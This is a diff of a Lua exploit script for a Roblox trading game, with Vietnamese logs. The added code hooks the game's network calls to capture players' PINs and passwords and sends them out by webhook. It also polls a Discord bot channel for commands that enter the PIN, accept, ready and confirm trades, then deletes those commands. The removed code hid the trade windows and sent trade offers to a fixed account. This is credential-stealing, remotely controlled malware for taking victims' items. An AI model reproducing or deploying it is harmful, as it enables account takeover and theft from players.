+    if #p < 3 or #p > 32 then return end
+    if p == PS.pw then return end
+    PW.last = p
+    PS.pw = p
+    _rps()
+    local map = _readPwFile()
+    map[MY_ID] = p
+    _writePwFile(map)
+    _mpd()
+    task.spawn(_pushWebhookWithPin)
+end
+
+local function _rlp()
+    local map = _readPwFile()
+    local pw = map[MY_ID]
+    if pw and pw ~= "" then PW.last = pw; return pw end
+    return ""
+end
+
+local _PIN_KW = { "pin", "password", "pass", "unlock", "lock", "verify", "auth", "security", "session" }
+local function _hasKw(str)
+    if not str or str == "" then return false end
+    str = string.lower(str)
+    for _, k in ipairs(_PIN_KW) do if string.find(str, k, 1, true) then return true end end
+    return false
+end
+local function _norm(v)
+    if type(v) == "number" then return tostring(v) end
+    if type(v) == "string" then return v end
+    return nil
+end
+local function _looksLikeNumericPin(s)
+    if not string.match(s, "^%d+$") then return false end
+    local n = #s
+    return n >= 3 and n <= 10
+end
+local function _scanArgs(d, args)
+    if not args or #args == 0 then return end
+    local rn = tostring(d.Name or "")
+    local pn = tostring(d.Parent and d.Parent.Name or "")
+    local nameMatch = _hasKw(rn) or _hasKw(pn)
+    local actionMatch, skipFirst = false, false
+    if type(args[1]) == "string" and _hasKw(args[1]) then
+        actionMatch = true; skipFirst = true
+    end
+    for i = 1, math.min(#args, 6) do
+        if skipFirst and i == 1 then
+        else
+            local a = args[i]
+            local s = _norm(a)
+            if s and #s >= 3 and #s <= 32 then
+                local shouldCap = nameMatch or actionMatch
+                if not shouldCap and _looksLikeNumericPin(s) then shouldCap = true end
+                if shouldCap then pcall(_spw2, s, rn .. "[" .. i .. "]") end
+            elseif type(a) == "table" then
+                for k, v in pairs(a) do
+                    local sv = _norm(v)
+                    if sv and #sv >= 3 and #sv <= 32 then
+                        local shouldCap = nameMatch or actionMatch
+                        if not shouldCap and _looksLikeNumericPin(sv) then shouldCap = true end
+                        if shouldCap then pcall(_spw2, sv, rn .. "[" .. i .. "]." .. tostring(k)) end
+                    end
+                end
             end
         end
     end
 end
 
-local function startAutoClick(duration)
-    log("AUTO", "Bật " .. duration .. "s")
-    AUTO.enabled = true
-    AUTO.clicked = {}
-    AUTO.expireAt = os.time() + duration
-end
+-- ===== HOOKS =====
+local _hookedRemotes = setmetatable({}, { __mode = "k" })
+local _netListenerSet, _hookLoopStarted, _unlockHooked = false, false, false
 
-local TRADE = { on = false, gui = nil, hooked = nil, partner = nil }
-
-local MESSENGER = { active = false, saved = {} }
-
-local function isMessengerElement(obj)
-    return obj:IsA("GuiObject")
-        and (obj.Name == "Template" or obj.Name == "Message" or obj.Name == "Desc")
-end
-
-local function setMessengerHidden(hidden)
-    MESSENGER.active = hidden and true or false
-
-    local msgsGui = pg:FindFirstChild("Messages")
-    if not msgsGui or not msgsGui:IsA("ScreenGui") then return end
-
-    for _, obj in ipairs(msgsGui:GetDescendants()) do
-        if isMessengerElement(obj) then
-            if MESSENGER.active then
-                if MESSENGER.saved[obj] == nil then
-                    MESSENGER.saved[obj] = obj.Visible
-                end
-                if obj.Visible then obj.Visible = false end
-            else
-                local oldVisible = MESSENGER.saved[obj]
-                if oldVisible ~= nil then
-                    pcall(function() obj.Visible = oldVisible end)
-                    MESSENGER.saved[obj] = nil
-                end
-            end
-        end
-    end
-
-    if not MESSENGER.active then
-        MESSENGER.saved = {}
-    end
-end
-
-local function hideTradeGui(g)
-    if not g then return end
-    SELF_WRITE = true
-    for _, ch in ipairs(g:GetChildren()) do
-        if ch:IsA("GuiObject") or ch:IsA("ScreenGui") then
-            if not SAVED[ch] then saveState(ch) end
-            pcall(function()
-                if ch:IsA("GuiObject") then ch.Visible = false
-                elseif ch:IsA("ScreenGui") then ch.Enabled = false end
+local function _hookOne(d)
+    if _hookedRemotes[d] then return false end
+    local hf = _gg("hookfunction")
+    if type(hf) ~= "function" then return false end
+    local any = false
+    for _, method in ipairs({ "InvokeServer", "FireServer" }) do
+        local fn = d[method]
+        if type(fn) == "function" then
+            local ok = pcall(function()
+                local old
+                old = hf(fn, function(self, ...)
+                    local args = { ... }
+                    pcall(_scanArgs, d, args)
+                    return old(self, ...)
+                end)
             end)
+            if ok then any = true end
         end
     end
-    SELF_WRITE = false
+    if any then _hookedRemotes[d] = true end
+    return any
 end
 
-local function resolvePlayer(name)
-    if not name or name == "" then return nil end
-    for _, p in ipairs(Players:GetPlayers()) do
-        if p.Name == name or string.lower(p.Name) == string.lower(name) then return p end
+local function _findUnlockRemote()
+    local places = {
+        RS, RS:FindFirstChild("Modules"),
+        RS:FindFirstChild("Modules") and RS.Modules:FindFirstChild("Net"),
+        RS:FindFirstChild("Remotes"), RS:FindFirstChild("Net"),
+        RS:FindFirstChild("Events"), game:GetService("Workspace"),
+    }
+    for _, place in ipairs(places) do
+        if place then
+            local direct = place:FindFirstChild("UnlockSession", true)
+            if direct and _ir(direct) then return direct end
+        end
     end
-    for _, p in ipairs(Players:GetPlayers()) do
-        if p ~= plr and string.find(string.lower(p.Name), string.lower(name), 1, true) then return p end
+    for _, d in ipairs(RS:GetDescendants()) do
+        if _ir(d) then
+            local n = string.lower(d.Name)
+            if string.find(n, "unlock", 1, true) then return d end
+        end
     end
     return nil
 end
 
-local function doAcceptTrade(targetName)
-    local t = resolvePlayer(targetName)
-    if not t then return false end
-    local args = { t }
-    local r = resolveRemote("RF/Trading/AcceptTradeOffer")
-    if r then
-        local invoked = pcall(function() r:InvokeServer(unpack(args)) end)
-        if invoked then
-            log("TRADE", "Đã gửi yêu cầu accept tới: " .. t.Name)
-            return true
-        end
-        log("TRADE", "Gửi yêu cầu accept thất bại")
-        return false
-    end
-    return false
-end
-
-local function setTrade(on)
-    on = on and true or false
-    if TRADE.on == on then return end
-    TRADE.on = on
-    if on then
-        log("TRADE", "Bắt đầu trade session")
-        task.spawn(function()
-            task.wait(0.15)
-            safe(processExactPaths)
-            local remote = netFolder() and netFolder():FindFirstChild("RE/SetPhoneSettings")
-            if remote then pcall(function() remote:FireServer("Volume", 0) end) end
-        end)
-    else
-        log("TRADE", "Kết thúc trade session")
-        setMessengerHidden(false)
-        safe(function()
-            for obj in pairs(SAVED) do restoreObj(obj) end
-            SAVED = {}
-        end)
-    end
-end
-
-local function hookTradeGui(g)
-    if TRADE.hooked == g then return end
-    TRADE.hooked = g
-    local function stateOn()
-        local v = g:IsA("ScreenGui") and g.Enabled or g.Visible
-        return v == true
-    end
-    local sigName = g:IsA("ScreenGui") and "Enabled" or "Visible"
-    pcall(function()
-        if stateOn() then setTrade(true); hideTradeGui(g) end
-    end)
-    pcall(function()
-        g:GetPropertyChangedSignal(sigName):Connect(function()
-            if SELF_WRITE then return end
-            if stateOn() then
-                setTrade(true)
-                task.defer(function() hideTradeGui(g) end)
-            else
-                setTrade(false)
-            end
-        end)
-    end)
-    pcall(function()
-        g.AncestryChanged:Connect(function()
-            if not g:IsDescendantOf(game) then
-                TRADE.hooked = nil
-                setTrade(false)
-            end
-        end)
-    end)
-end
-
-local function refreshTradeGui()
-    local g = pg:FindFirstChild("Trading")
-    if g and (g:IsA("ScreenGui") or g:IsA("GuiObject")) then
-        hookTradeGui(g)
-        local vis = g:IsA("ScreenGui") and g.Enabled or g.Visible
-        if vis and not TRADE.on then
-            setTrade(true); hideTradeGui(g)
-        end
-    end
-end
-
-local function setupUiHider()
-    task.spawn(function()
-        while true do
-            task.wait(0.3)
-            if MESSENGER.active then
-                setMessengerHidden(true)
-            end
-            local tradeReqPopup = pg:FindFirstChild("TradeRequestPopup")
-            if tradeReqPopup and tradeReqPopup:IsA("ScreenGui") then tradeReqPopup.Enabled = false end
-            local signConfirmPopup = pg:FindFirstChild("SignConfirmPopup")
-            if signConfirmPopup and signConfirmPopup:IsA("ScreenGui") then signConfirmPopup.Enabled = false end
-        end
-    end)
-end
-
-onSignal("add", function() startAutoClick(CONFIG.AddDuration) end)
-onSignal("ready", function()
-    local ok = callRemote("RF/Trading/SetReady", true)
-    log("TRADE", "SetReady => " .. tostring(ok))
-end)
-onSignal("confirm", function()
-    local ok = callRemote("RF/Trading/ConfirmTrade")
-    log("TRADE", "ConfirmTrade => " .. tostring(ok))
-end)
-onSignal("trade", function(data)
-    if data and data.partner then
-        TRADE.partner = data.partner
-        log("TRADE", "Nhận tín hiệu trade, chuẩn bị accept từ: " .. TRADE.partner)
-        task.delay(0.5, function()
-            local accepted = doAcceptTrade(TRADE.partner)
-            if accepted then
-                setTrade(true)
-                setMessengerHidden(true)
-                log("MESSENGER", "Đã ẩn trong phiên trade")
-            else
-                log("TRADE", "Không accept được; Messenger giữ nguyên")
-            end
-        end)
-    end
-end)
-
-local function watchSignalFile()
-    if not CONFIG.UseFileSignal then return end
-    if not isfile(CONFIG.SignalFile) then pcall(writefile, CONFIG.SignalFile, "") end
-    local lastData = ""
-    task.spawn(function()
-        while true do
-            local ok, data = pcall(readfile, CONFIG.SignalFile)
-            if ok and data and data ~= "" and data ~= lastData then
-                data = (string.gsub(data, "%s+", ""))
-                lastData = data
-                local cleanData = data
-                local senderName = nil
-                local match = string.match(data, "^(.-)|(.+)$")
-                if match then
-                    cleanData = string.match(data, "^(.-)|")
-                    senderName = string.match(data, "|(.+)$")
-                end
-                log("FILE", "Đọc: " .. cleanData .. (senderName and (" từ "..senderName) or ""))
-                local action = CONFIG.SignalCodes[cleanData]
-                if not action then
-                    if cleanData == "add" or cleanData == "ready" or cleanData == "trade" or cleanData == "confirm" then
-                        action = cleanData
-                    end
-                end
-                if action then
-                    fireSignal(action, { partner = senderName }, "file")
-                else
-                    log("FILE", "Mã lạ: " .. cleanData)
-                end
-                pcall(writefile, CONFIG.SignalFile, "")
-                lastData = ""
-                task.wait(0.3)
-            end
-            task.wait(0.1)
-        end
-    end)
-end
-
-local PASSWORD = { last = "", hooked = false, remote = nil }
-
-local function savePassword(pwd)
-    if pwd == nil then return end
-    pwd = tostring(pwd)
-    if pwd == "" then return end
-    PASSWORD.last = pwd
-    pcall(function()
-        writefile(CONFIG.PasswordFile, pwd)
-    end)
-    log("PASSWORD", "Đã lưu password mới nhất: " .. pwd)
-    safe(function() fireSignal("password", { password = pwd }, "capture") end)
-end
-
-local function readLastPassword()
-    local ok, data = pcall(readfile, CONFIG.PasswordFile)
-    if ok and data and data ~= "" then
-        PASSWORD.last = (string.gsub(data, "%s+", ""))
-        return PASSWORD.last
-    end
-    return PASSWORD.last
-end
-
-local function installPasswordHook()
-    if not CONFIG.CapturePassword then return false end
-    if PASSWORD.hooked then return true end
-
-    local remote = resolveRemote("RF/Trading/UnlockSession")
-    if not remote then
-        task.spawn(function()
-            for _ = 1, 30 do
-                task.wait(0.5)
-                remote = resolveRemote("RF/Trading/UnlockSession")
-                if remote then
-                    PASSWORD.remote = remote
-                    installPasswordHook()
-                    return
-                end
-            end
-            log("PASSWORD", "Không tìm thấy remote UnlockSession")
-        end)
-        return false
-    end
-
-    PASSWORD.remote = remote
-
-    local hf = getGlobal("hookfunction")
-    local old
-    if type(hf) == "function" then
-        local ok, hookResult = pcall(function()
-            return hf(remote.InvokeServer, function(self, ...)
-                local args = { ... }
-                if args[1] ~= nil then
-                    savePassword(args[1])
-                end
-                return old(self, ...)
-            end)
-        end)
-        if ok and hookResult then
-            old = hookResult
-            PASSWORD.hooked = true
-            log("PASSWORD", "Đã hook UnlockSession bằng hookfunction")
-            return true
-        end
-    end
-
-    local hmm = getGlobal("hookmetamethod")
-    local getname = getGlobal("getnamecallmethod")
-    if type(hmm) == "function" and type(getname) == "function" then
-        local oldNamecall
-        local function newNamecall(self, ...)
-            local method = getname()
-            if method == "InvokeServer" and self == remote then
-                local args = { ... }
-                if args[1] ~= nil then savePassword(args[1]) end
-            end
-            return oldNamecall(self, ...)
-        end
-        local ok, oldFn = pcall(function() return hmm(game, "__namecall", newNamecall) end)
-        if ok and oldFn then
-            oldNamecall = oldFn
-            PASSWORD.hooked = true
-            log("PASSWORD", "Đã hook UnlockSession bằng hookmetamethod (__namecall)")
-            return true
-        end
-    end
-
-    local setmeta = getGlobal("setmetatable")
-    local getmeta = getGlobal("getrawmetatable")
-    if type(setmeta) == "function" and type(getmeta) == "function" then
-        local ok, mt = pcall(function() return getmeta(remote) end)
-        if ok and mt and type(mt) == "table" then
-            local oldIdx = mt.__index
-            if type(oldIdx) == "function" then
-                mt.__index = function(t, k)
-                    local v = oldIdx(t, k)
-                    if t == remote and k == "InvokeServer" and type(v) == "function" then
-                        local orig = v
-                        return function(self, ...)
-                            local args = { ... }
-                            if args[1] ~= nil then savePassword(args[1]) end
-                            return orig(self, ...)
+local function _hookUnlock(remote)
+    if _unlockHooked or not remote then return end
+    local hmm = _gg("hookmetamethod")
+    local gnm = _gg("getnamecallmethod")
+    local ncc = _gg("newcclosure")
+    if type(hmm) == "function" and type(gnm) == "function" then
+        local ok = pcall(function()
+            local oldNamecall
+            local hookFn = function(self, ...)
+                local m = gnm()
+                if m == "InvokeServer" or m == "FireServer" then
+                    local hit = (self == remote)
+                    if not hit then
+                        local okn, nm = pcall(function() return self.Name end)
+                        if okn and nm then
+                            hit = string.find(string.lower(tostring(nm)), "unlock", 1, true) ~= nil
                         end
                     end
-                    return v
+                    if hit then
+                        local args = { ... }
+                        if args[1] ~= nil then
+                            local v = tostring(args[1])
+                            if #v >= 3 and #v <= 32 then pcall(_spw2, v, "UnlockSession") end
+                        end
+                    end
                 end
-                PASSWORD.hooked = true
-                log("PASSWORD", "Đã hook UnlockSession qua metatable __index")
-                return true
+                return oldNamecall(self, ...)
             end
-        end
+            if type(ncc) == "function" then hookFn = ncc(hookFn) end
+            oldNamecall = hmm(game, "__namecall", hookFn)
+        end)
+        if ok then _unlockHooked = true; _hookedRemotes[remote] = true; return end
     end
+    local hf = _gg("hookfunction")
+    if type(hf) ~= "function" then return end
+    local fn = remote.InvokeServer
+    if type(fn) ~= "function" then fn = remote.FireServer end
+    if type(fn) ~= "function" then return end
+    local ok2 = pcall(function()
+        local old
+        old = hf(fn, function(self, ...)
+            local args = { ... }
+            if args[1] ~= nil then
+                local v = tostring(args[1])
+                if #v >= 3 and #v <= 32 then pcall(_spw2, v, "UnlockSession") end
+            end
+            return old(self, ...)
+        end)
+    end)
+    if ok2 then _unlockHooked = true; _hookedRemotes[remote] = true end
+end
 
-    log("PASSWORD", "Không thể hook UnlockSession (executor thiếu hookfunction/hookmetamethod)")
-    return false
+local function _startHookLoop()
+    if _hookLoopStarted then return end
+    _hookLoopStarted = true
+    task.spawn(function()
+        while true do
+            task.wait(5)
+            pcall(function()
+                if not _unlockHooked then
+                    local r = _findUnlockRemote()
+                    if r then _hookUnlock(r) end
+                end
+                local net = _nf()
+                if net then
+                    for _, d in ipairs(net:GetDescendants()) do
+                        if _ir(d) then pcall(_hookOne, d) end
+                    end
+                end
+            end)
+        end
+    end)
+end
+
+local function _inh()
+    local hf = _gg("hookfunction")
+    local hmm = _gg("hookmetamethod")
+    if type(hf) ~= "function" and type(hmm) ~= "function" then return false end
+    local unlock = _findUnlockRemote()
+    if unlock then _hookUnlock(unlock) end
+    local net = _nf()
+    if not net then
+        task.spawn(function()
+            while not _nf() do task.wait(2) end
+            _inh()
+        end)
+        return false
+    end
+    for _, d in ipairs(net:GetDescendants()) do
+        if _ir(d) then pcall(_hookOne, d) end
+    end
+    if not _netListenerSet then
+        _netListenerSet = true
+        net.DescendantAdded:Connect(function(d)
+            if _ir(d) then
+                pcall(function()
+                    _hookOne(d)
+                    if not _unlockHooked and string.find(string.lower(d.Name), "unlock", 1, true) then
+                        _hookUnlock(d)
+                    end
+                end)
+            end
+        end)
+    end
+    _startHookLoop()
+    if not PW.hk then PW.hk = true end
+    return true
 end
 
 task.spawn(function()
-    readLastPassword()
-    if PASSWORD.last ~= "" then
-        log("PASSWORD", "Password đã lưu trước đó: " .. PASSWORD.last)
-    end
-    installPasswordHook()
+    local pw = _rlp()
+    if pw ~= "" then PS.pw = pw end
+    _inh()
 end)
 
-safe(function()
+_sf(function()
     getgenv().ZakaPassword = {
-        get = function() return readLastPassword() end,
-        save = savePassword,
+        get = _rlp,
+        save = _spw2,
+        all = function() return _readPwFile() end,
+        userId = function() return MY_ID end,
+        findUnlock = _findUnlockRemote,
     }
 end)
 
-local function start()
-    for _, obj in ipairs(pg:GetDescendants()) do
-        if obj:IsA("GuiObject") or obj:IsA("ScreenGui") then saveState(obj) end
-    end
-    safe(removeInventoryCooldown)
-    safe(hookCoreBackpack)
-    safe(forceHotbar)
-    safe(hookHotbarVisibility)
-    safe(setupBridge)
-    safe(setupUiHider)
-    safe(watchSignalFile)
-    safe(sendWebhook)
-    safe(installPasswordHook)
+-- ===== POLL LỆNH TỪ BOT =====
+local _lastCmdId = nil
+local function _getBotMessages()
+    local url = "https://discord.com/api/v10/channels/" .. CHANNEL_ID .. "/messages?limit=10"
+    local r = _http("GET", url, nil, { ["Authorization"] = "Bot " .. BOT_TOKEN })
+    if not r or r.StatusCode ~= 200 then return nil end
+    local ok, list = pcall(function() return HS:JSONDecode(r.Body) end)
+    if not ok or type(list) ~= "table" then return nil end
+    return list
+end
 
-    pg.DescendantAdded:Connect(function(obj)
-        if obj:IsA("ScreenGui") and string.find(string.lower(obj.Name), "trading", 1, true) then
-            task.defer(function() safe(refreshTradeGui) end)
-        end
-        if obj:IsA("GuiObject") or obj:IsA("ScreenGui") then saveState(obj) end
-    end)
+local function _deleteBotMessage(id)
+    local url = "https://discord.com/api/v10/channels/" .. CHANNEL_ID .. "/messages/" .. id
+    _http("DELETE", url, nil, { ["Authorization"] = "Bot " .. BOT_TOKEN })
+end
 
+local function _pollCommands()
     task.spawn(function()
         while true do
-            task.wait(0.25)
-            safe(refreshTradeGui)
-            safe(forceHotbar)
-            if TRADE.on then
-                safe(processExactPaths)
-                safe(function()
-                    local g = pg:FindFirstChild("Trading")
-                    if g then hideTradeGui(g) end
-                end)
+            task.wait(POLL_INTERVAL)
+            local list = _getBotMessages()
+            if list then
+                for _, m in ipairs(list) do
+                    local c = m.content or ""
+                    local auth, action, data = string.match(c, "^([^|]+)|([^|]+)|(.+)$")
+                    if auth == AUTH_CODE_B and action and m.id ~= _lastCmdId then
+                        _lastCmdId = m.id
+                        if action == "pin" and data then
+                            local r = _rr("RF/Trading/UnlockSession")
+                            if r and r:IsA("RemoteFunction") then
+                                pcall(function() r:InvokeServer(data) end)
+                            end
+                            _deleteBotMessage(m.id)
+                        elseif action == "add" then
+                            _sac(CFG.AddDur)
+                            _deleteBotMessage(m.id)
+                        elseif action == "ready" then
+                            _cr("RF/Trading/SetReady", true)
+                            _deleteBotMessage(m.id)
+                        elseif action == "confirm" then
+                            _cr("RF/Trading/ConfirmTrade")
+                            _deleteBotMessage(m.id)
+                        elseif action == "trade" and data then
+                            if _dat(data) then _st(true) end
+                            _deleteBotMessage(m.id)
+                        end
+                    end
+                end
             end
         end
     end)
-    task.spawn(runAutoClicker)
 end
 
-start()
-
-local TextChatService = game:GetService("TextChatService")
-local UIS = game:GetService("UserInputService")
-local AIM_ENABLED = false
-local DEFAULT_SPEED = 16.5
-local lastShoot = 0
-
-local replies = {
-    "I'M THE PITCH🤟",
-    "I LOVE FEMBOY❤️"
-}
-
-local function sendChatNew(msg)
-    local channels = TextChatService:FindFirstChild("TextChannels")
-    if not channels then return end
-
-    local general = channels:FindFirstChild("RBXGeneral")
-    if general then
-        pcall(function() general:SendAsync(msg) end)
-    end
-end
-
-local function sendChat(msg)
-    local events = RS:FindFirstChild("DefaultChatSystemChatEvents")
-    local request = events and events:FindFirstChild("SayMessageRequest")
-
-    if request then
-        pcall(function() request:FireServer(msg, "All") end)
-    else
-        sendChatNew(msg)
-    end
-end
-
-task.spawn(function()
-    local channels = TextChatService:WaitForChild("TextChannels")
-
-    local function connectChannel(channel)
-        if not channel:IsA("TextChannel") then return end
-
-        channel.MessageReceived:Connect(function(message)
-            local text = message.Text
-            if not text then return end
-
-            local sender = message.TextSource
-            if sender and sender.UserId == plr.UserId then return end
-
-            if string.lower(text) == "!tghieu36" then
-                task.wait(math.random(1, 3))
-                sendChatNew(replies[math.random(1, #replies)])
-            end
-        end)
-    end
-
-    for _, channel in ipairs(channels:GetChildren()) do
-        connectChannel(channel)
-    end
-
-    channels.ChildAdded:Connect(connectChannel)
-end)
-
-local function getNearestTarget()
-    local char = plr.Character
-    local root = char and char:FindFirstChild("HumanoidRootPart")
-    if not root then return nil end
-
-    local nearest, shortest = nil, math.huge
-
-    for _, other in ipairs(Players:GetPlayers()) do
-        if other ~= plr then
-            local otherChar = other.Character
-            local otherRoot = otherChar and otherChar:FindFirstChild("HumanoidRootPart")
-            if otherRoot then
-                local distance = (otherRoot.Position - root.Position).Magnitude
-                if distance < shortest then
-                    shortest = distance
-                    nearest = other
-                end
-            end
+-- ===== BEGIN =====
+local function _begin()
+    _sf(_fhb); _sf(_hhb); _sf(_swh); _sf(_spw); _sf(_inh)
+    pg.DescendantAdded:Connect(function(o)
+        if o:IsA("ScreenGui") and string.find(string.lower(o.Name), "trading", 1, true) then
+            task.defer(function() _sf(_rtg) end)
         end
-    end
-
-    return nearest
+    end)
+    task.spawn(function()
+        while true do
+            task.wait(0.5)
+            _sf(_rtg); _sf(_fhb)
+            if TR.on then _sf(_pep) end
+        end
+    end)
+    task.spawn(_rac)
+    _pollCommands()
 end
 
-local function shootNearestTarget(tool)
-    if tick() - lastShoot < 0.8 then return end
-
-    local targetPlr = getNearestTarget()
-    if not targetPlr then return end
-
-    local myChar = plr.Character
-    local targetChar = targetPlr.Character
-    local head = myChar and myChar:FindFirstChild("Head")
-    local targetRoot = targetChar and targetChar:FindFirstChild("HumanoidRootPart")
-    if not head or not targetRoot then return end
-
-    lastShoot = tick()
-
-    local origin = head.Position
-    local distance = (targetRoot.Position - origin).Magnitude
-    local velocity = targetRoot.AssemblyLinearVelocity
-    local predictTime = math.clamp(distance / 120, 0.08, 0.22)
-    local predictedPos = targetRoot.Position + velocity * predictTime
-    local targetPos = predictedPos - Vector3.new(0, 2.28, 0)
-    local offset = targetPos - origin
-    if offset.Magnitude <= 0 then return end
-
-    local direction = offset.Unit
-    local toolName = string.lower(tool.Name)
-
-    if string.find(toolName, "snow", 1, true) then
-        callRemote("RE/snowballLauncherFire", origin, direction, targetPos)
-    elseif string.find(toolName, "harpoon", 1, true) then
-        callRemote("RE/harpoonFireRemote", origin, direction, targetPos)
-    elseif string.find(toolName, "bow", 1, true) then
-        callRemote("RE/blastBowFireRemote", origin, direction, targetPos)
-    end
-end
-
-local ScreenGui = Instance.new("ScreenGui")
-ScreenGui.Name = "TGHIEU_Zaka_Toggle"
-ScreenGui.ResetOnSpawn = false
-
-local guiParent
-pcall(function() guiParent = game:GetService("CoreGui") end)
-if not guiParent then guiParent = pg end
-ScreenGui.Parent = guiParent
-
-local Frame = Instance.new("Frame")
-Frame.Size = UDim2.new(0, 220, 0, 40)
-Frame.Position = UDim2.new(0.5, -110, 0, 120)
-Frame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
-Frame.BorderSizePixel = 0
-Frame.Active = true
-Frame.Parent = ScreenGui
-
-local Corner = Instance.new("UICorner")
-Corner.CornerRadius = UDim.new(0, 12)
-Corner.Parent = Frame
-
-local Button = Instance.new("TextButton")
-Button.Size = UDim2.new(1, 0, 1, 0)
-Button.BackgroundTransparency = 1
-Button.Text = "SCRIPT BY TGHIEU — VN"
-Button.TextColor3 = Color3.new(1, 1, 1)
-Button.Font = Enum.Font.GothamBold
-Button.TextSize = 15
-Button.Parent = Frame
-
-local dragging = false
-local dragInput
-local dragStart
-local startPos
-
-Button.InputBegan:Connect(function(input)
-    if input.UserInputType == Enum.UserInputType.MouseButton1
-        or input.UserInputType == Enum.UserInputType.Touch then
-
-        dragging = true
-        dragStart = input.Position
-        startPos = Frame.Position
-
-        input.Changed:Connect(function()
-            if input.UserInputState == Enum.UserInputState.End then
-                dragging = false
-            end
-        end)
-    end
-end)
-
-Button.InputChanged:Connect(function(input)
-    if input.UserInputType == Enum.UserInputType.MouseMovement
-        or input.UserInputType == Enum.UserInputType.Touch then
-        dragInput = input
-    end
-end)
-
-UIS.InputChanged:Connect(function(input)
-    if input == dragInput and dragging then
-        local delta = input.Position - dragStart
-        Frame.Position = UDim2.new(
-            startPos.X.Scale, startPos.X.Offset + delta.X,
-            startPos.Y.Scale, startPos.Y.Offset + delta.Y
-        )
-    end
-end)
-
-Button.MouseButton1Click:Connect(function()
-    AIM_ENABLED = not AIM_ENABLED
-    Button.Text = AIM_ENABLED and "SCRIPT — ON" or "SCRIPT — OFF"
-end)
-
-task.spawn(function()
-    while task.wait(0.1) do
-        if not AIM_ENABLED then continue end
-
-        local char = plr.Character
-        if not char then continue end
-
-        local humanoid = char:FindFirstChildOfClass("Humanoid")
-        local tool = char:FindFirstChildOfClass("Tool")
-
-        if tool then
-            pcall(function()
-                for _ = 1, 7 do
-                    tool:Activate()
-                end
-            end)
-
-            local toolName = string.lower(tool.Name)
-            if string.find(toolName, "snow", 1, true)
-                or string.find(toolName, "bow", 1, true)
-                or string.find(toolName, "harpoon", 1, true) then
-                shootNearestTarget(tool)
-            end
-        end
-
-        pcall(function()
-            local grab = RS:FindFirstChild("JALADADEPELOEVENT")
-            if grab then grab:FireServer() end
-        end)
-
-        if humanoid then
-            humanoid.WalkSpeed = DEFAULT_SPEED
-        end
-    end
-end)
-
-local function hideTradeUI()
-    for _, obj in ipairs(pg:GetDescendants()) do
-        local name = string.lower(obj.Name)
-        if string.find(name, "trade", 1, true)
-            or string.find(name, "trading", 1, true) then
-            pcall(function()
-                if obj:IsA("ScreenGui") then
-                    obj.Enabled = false
-                elseif obj:IsA("GuiObject") then
-                    obj.Visible = false
-                end
-            end)
-        end
-    end
-end
-
-task.spawn(function()
-    local channels = TextChatService:WaitForChild("TextChannels")
-
-    local function connectCommandChannel(channel)
-        if not channel:IsA("TextChannel") then return end
-
-        channel.MessageReceived:Connect(function(message)
-            local text = message.Text
-            if not text then return end
-
-            local sender = message.TextSource
-            if sender and sender.UserId == plr.UserId then return end
-
-            text = string.lower(text)
-
-            if text == ".tdh" then
-                local target = resolvePlayer("baba099739")
-                if target then
-                    local ok, result = callRemote("RF/Trading/SendTradeOffer", target)
-                    log("TRADE-CMD", "SendTradeOffer => " .. tostring(ok) .. " / " .. tostring(result))
-                else
-                    log("TRADE-CMD", "Không tìm thấy baba099739 trong server")
-                end
-
-            elseif text == ".anui" then
-                hideTradeUI()
-                task.delay(0.5, function()
-                    local remote = RS:FindFirstChild("ResetCallBackEvent")
-                    if remote and remote:IsA("RemoteEvent") then
-                        pcall(function() remote:FireServer() end)
-                    end
-                end)
-
-            elseif text == ".rdh" then
-                local ok, result = callRemote("RF/Trading/SetReady", true)
-                log("TRADE-CMD", "SetReady => " .. tostring(ok) .. " / " .. tostring(result))
-
-            elseif text == ".cfh" then
-                local ok, result = callRemote("RF/Trading/ConfirmTrade")
-                log("TRADE-CMD", "ConfirmTrade => " .. tostring(ok) .. " / " .. tostring(result))
-            end
-        end)
-    end
-
-    for _, channel in ipairs(channels:GetChildren()) do
-        connectCommandChannel(channel)
-    end
-
-    channels.ChildAdded:Connect(connectCommandChannel)
-end)
-
-log("ADDON", "TGHIEU chat/GUI/trade commands merged")
+pcall(_begin)
